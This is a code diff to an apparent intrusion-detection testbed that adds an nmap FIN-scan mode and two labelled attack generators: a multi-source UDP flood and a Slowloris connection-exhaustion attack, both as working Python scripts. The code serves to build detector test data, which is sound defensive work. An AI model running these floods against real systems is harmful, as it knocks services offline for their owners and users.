@@ -258,6 +258,10 @@ class Iperf3Benign:
                                  ["iperf3", "-s", "-p", str(self.port), "-1"],
                                  stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
         time.sleep(0.5)
+        if self._server.poll() is not None:
+            raise RuntimeError(
+                f"iperf3 server exited immediately (code {self._server.returncode}); "
+                f"is iperf3 installed? (sudo apt install iperf3)")
         cmd = ["iperf3", "-c", self.dst_ip, "-p", str(self.port),
               "-t", str(self.duration), "--cport", str(self.cport),
               "-B", self.src_ip]
@@ -298,7 +302,7 @@ class NmapScan:
     def __init__(self, gt: GroundTruthRecorder, mode: str, src_ns: str, src_ip: str,
                 dst_ip: str, ports: List[int], max_rate: int = 500,
                 base_sport: int = 54000):
-        assert mode in ("syn", "null")
+        assert mode in ("syn", "null", "fin")
         self.gt, self.mode, self.src_ns, self.src_ip = gt, mode, src_ns, src_ip
         self.dst_ip, self.ports, self.max_rate, self.sport = \
             dst_ip, ports, max_rate, base_sport
@@ -306,9 +310,9 @@ class NmapScan:
         self._recs = []
 
     def run(self, timeout: float = 30) -> subprocess.CompletedProcess:
-        flag = "-sS" if self.mode == "syn" else "-sN"
-        cls = "syn_scan" if self.mode == "syn" else "null_scan"
-        gen = "nmap_syn" if self.mode == "syn" else "nmap_null"
+        flag = {"syn": "-sS", "null": "-sN", "fin": "-sF"}[self.mode]
+        cls = {"syn": "syn_scan", "null": "null_scan", "fin": "fin_scan"}[self.mode]
+        gen = {"syn": "nmap_syn", "null": "nmap_null", "fin": "nmap_fin"}[self.mode]
         for p in self.ports:
             self._recs.append(self.gt.add(self.src_ip, self.dst_ip, 6, self.sport, p,
                                           "attack", gen, attack_class=cls))
@@ -374,3 +378,139 @@ while time.time() < end:
         _kill(self._proc)
         if self._rec and self._rec.end_ts is None:
             self.gt.end(self._rec)
+
+
+class DdosFloodAttack:
+    """
+    Distributed UDP flood from multiple source hosts to a single target.
+    Each source runs a paced UDP sender (like RateSpikeAttack); the
+    aggregate traffic is the DDoS signal. No DPI rule matches this —
+    detection relies on the Isolation Forest scoring the volume anomaly.
+    """
+
+    def __init__(self, gt: GroundTruthRecorder,
+                 sources: List[Dict], dst_ip: str, dport: int,
+                 duration: int = 5, rate_per_source: int = 500,
+                 base_sport: int = 65000, payload_size: int = 64):
+        """
+        sources: list of {"ns": namespace, "ip": ip_address} dicts.
+        Each source gets base_sport + i as its fixed source port.
+        """
+        self.gt, self.sources, self.dst_ip, self.dport = gt, sources, dst_ip, dport
+        self.duration, self.rate_per_source = duration, rate_per_source
+        self.base_sport, self.payload_size = base_sport, payload_size
+        self._procs: List[subprocess.Popen] = []
+        self._recs: List = []
+
+    def start(self) -> None:
+        for i, src in enumerate(self.sources):
+            sport = self.base_sport + i
+            script = (
+                f"import socket, time\n"
+                f"s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)\n"
+                f"s.bind(({src['ip']!r}, {sport}))\n"
+                f"payload = b'x' * {self.payload_size}\n"
+                f"end = time.time() + {self.duration}\n"
+                f"n, t0 = 0, time.time()\n"
+                f"while time.time() < end:\n"
+                f"    s.sendto(payload, ({self.dst_ip!r}, {self.dport}))\n"
+                f"    n += 1\n"
+                f"    lag = t0 + n / {self.rate_per_source} - time.time()\n"
+                f"    if lag > 0:\n"
+                f"        time.sleep(lag)\n"
+            )
+            rec = self.gt.add(src["ip"], self.dst_ip, 17, sport, self.dport,
+                              "attack", "udp_ddos", attack_class="ddos_flood")
+            self._recs.append(rec)
+            proc = _ns_popen(src["ns"], ["python3", "-c", script],
+                             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            self._procs.append(proc)
+
+    def wait(self, timeout: Optional[float] = None) -> None:
+        for proc in self._procs:
+            try:
+                proc.wait(timeout=timeout)
+            except subprocess.TimeoutExpired:
+                pass
+        for rec in self._recs:
+            if rec.end_ts is None:
+                self.gt.end(rec)
+
+    def stop(self) -> None:
+        for proc in self._procs:
+            _kill(proc)
+        for rec in self._recs:
+            if rec.end_ts is None:
+                self.gt.end(rec)
+
+
+class SlowlorisAttack:
+    """
+    Slowloris: open many TCP connections to an HTTP server and send
+    partial headers very slowly, holding connections open. Each
+    connection is a separate ground-truth flow. No DPI rule matches
+    this — detection relies on the IF noticing many concurrent
+    low-throughput connections from the same source.
+    """
+
+    def __init__(self, gt: GroundTruthRecorder, src_ns: str, src_ip: str,
+                 dst_ip: str, dport: int = HTTP_PORT,
+                 n_connections: int = 10, duration: int = 10,
+                 base_sport: int = 66000):
+        self.gt, self.src_ns, self.src_ip = gt, src_ns, src_ip
+        self.dst_ip, self.dport = dst_ip, dport
+        self.n_connections, self.duration = n_connections, duration
+        self.base_sport = base_sport
+        self._proc: Optional[subprocess.Popen] = None
+        self._recs: List = []
+
+    def start(self) -> None:
+        for i in range(self.n_connections):
+            self._recs.append(self.gt.add(
+                self.src_ip, self.dst_ip, 6, self.base_sport + i, self.dport,
+                "attack", "slowloris", attack_class="slowloris"))
+        script = (
+            f"import socket, time\n"
+            f"socks = []\n"
+            f"for i in range({self.n_connections}):\n"
+            f"    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n"
+            f"    s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)\n"
+            f"    s.settimeout(4)\n"
+            f"    try:\n"
+            f"        s.bind(({self.src_ip!r}, {self.base_sport} + i))\n"
+            f"        s.connect(({self.dst_ip!r}, {self.dport}))\n"
+            f"        s.sendall(b'GET / HTTP/1.1\\r\\nHost: ' + {self.dst_ip!r}.encode() + b'\\r\\n')\n"
+            f"        socks.append(s)\n"
+            f"    except Exception:\n"
+            f"        try: s.close()\n"
+            f"        except Exception: pass\n"
+            f"end = time.time() + {self.duration}\n"
+            f"while time.time() < end and socks:\n"
+            f"    for s in list(socks):\n"
+            f"        try:\n"
+            f"            s.sendall(b'X-a: b\\r\\n')\n"
+            f"        except Exception:\n"
+            f"            socks.remove(s)\n"
+            f"    time.sleep(1)\n"
+            f"for s in socks:\n"
+            f"    try: s.close()\n"
+            f"    except Exception: pass\n"
+        )
+        self._proc = _ns_popen(self.src_ns, ["python3", "-c", script],
+                               stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+    def wait(self, timeout: Optional[float] = None) -> None:
+        if self._proc:
+            try:
+                self._proc.wait(timeout=timeout)
+            except subprocess.TimeoutExpired:
+                pass
+        for rec in self._recs:
+            if rec.end_ts is None:
+                self.gt.end(rec)
+
+    def stop(self) -> None:
+        _kill(self._proc)
+        for rec in self._recs:
+            if rec.end_ts is None:
+                self.gt.end(rec)
